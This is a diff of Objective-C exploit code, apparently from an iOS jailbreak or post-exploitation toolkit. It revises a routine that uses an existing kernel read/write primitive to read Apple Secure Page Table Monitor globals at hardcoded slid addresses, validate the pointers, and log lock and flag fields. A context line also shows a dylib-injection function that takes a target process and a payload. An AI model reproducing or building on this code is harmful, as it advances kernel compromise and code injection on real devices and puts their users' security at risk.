@@ -15156,16 +15156,24 @@ BOOL krw_duo_sptm_read(krw_log_block_t logger, NSError **error) {
     RCLog(logger, @"RC DUO SPTM_BEGIN slide=0x%016llx base=0x%016llx",
           (unsigned long long)slide, (unsigned long long)info.kernelBase);
 
-    uint64_t H = 0, stateObject = 0;
-    BOOL hasH = RCReadSptmMaybeSlid("H_global", 0xfffffff0270921B8ULL,
-                                    slide, YES, &H, logger);
-    BOOL hasState = RCReadSptmMaybeSlid("state_object", 0xfffffc000006C1F0ULL,
-                                        slide, NO, &stateObject, logger);
-    RCLog(logger, @"RC DUO SPTM_CMP H=0x%016llx state=0x%016llx equal=%d",
-          (unsigned long long)H, (unsigned long long)stateObject,
-          hasH && hasState && H == stateObject);
+    /* DeviceTree first: it never touches the KRW read path that can hang. */
+    RCReadSptmDeviceTree(logger);
 
-    if (hasH && H) {
+    /* The H global address is from the SPTM disassembly VA space
+     * (base 0xfffffff027000000). Try it with the kernel slide applied. */
+    uint64_t hSlid = 0xfffffff0270921B8ULL + slide;
+    uint64_t H = 0;
+    NSError *hError = nil;
+    BOOL hasH = RCRead64(hSlid, &H, &hError, @"sptm");
+    RCLog(logger, @"RC DUO SPTM_RD H_global addr=0x%016llx ok=%d value=0x%016llx error=%@",
+          (unsigned long long)hSlid, hasH, (unsigned long long)H,
+          hError.localizedDescription ?: @"none");
+    BOOL hCanonical = hasH && H != 0 && (H >> 48) == 0xFFFF;
+    RCLog(logger, @"RC DUO SPTM_HCANON value=0x%016llx canonical=%d",
+          (unsigned long long)H, hCanonical);
+    RCLog(logger, @"RC DUO SPTM_NOTE state_object@0xfffffc000006C1F0 skipped: AGX firmware VA space, previous read hung here");
+
+    if (hCanonical) {
         RCReadSptmWord("H+0x60_ttbat_lock", H + 0x60, logger);
         RCReadSptmWord("H+0x78_slot_array", H + 0x78, logger);
         RCReadSptmWord("H+0x80_enabled_flags", H + 0x80, logger);
@@ -15174,19 +15182,19 @@ BOOL krw_duo_sptm_read(krw_log_block_t logger, NSError **error) {
         RCReadSptmWord("H+0x648_gate27_2", H + 0x648, logger);
         uint64_t slotCtx = 0;
         NSError *slotErr = nil;
-        if (RCRead64(H + 0x138, &slotCtx, &slotErr, @"sptm") && slotCtx)
+        if (RCRead64(H + 0x138, &slotCtx, &slotErr, @"sptm") && slotCtx &&
+            (slotCtx >> 48) == 0xFFFF) {
             RCReadSptmWord("slotCtx+0x18_context_id", slotCtx + 0x18, logger);
+        } else {
+            RCLog(logger, @"RC DUO SPTM_RD slotCtx skip value=0x%016llx canonical=0",
+                  (unsigned long long)slotCtx);
+        }
+    } else {
+        RCLog(logger, @"RC DUO SPTM_NOTE H is not a kernel pointer: H+offsets reads skipped (no dereference of garbage)");
     }
-    if (hasState && stateObject) {
-        RCReadSptmWord("state+0x10_dekker_lock", stateObject + 0x10, logger);
-        RCReadSptmByte("state+0x11_flag", stateObject + 0x11, logger);
-        RCReadSptmByte("state+0x14_flag", stateObject + 0x14, logger);
-        RCReadSptmWord("state+0x638_flag", stateObject + 0x638, logger);
-        RCReadSptmWord("state+0x640_flag", stateObject + 0x640, logger);
-    }
-    RCReadSptmDeviceTree(logger);
-    RCLog(logger, @"RC DUO SPTM_DONE hasH=%d hasState=%d", hasH, hasState);
-    return hasH || hasState;
+    RCLog(logger, @"RC DUO SPTM_DONE hasH=%d hCanonical=%d hasState=0",
+          hasH, hCanonical);
+    return hasH && hCanonical;
 }
 
 BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
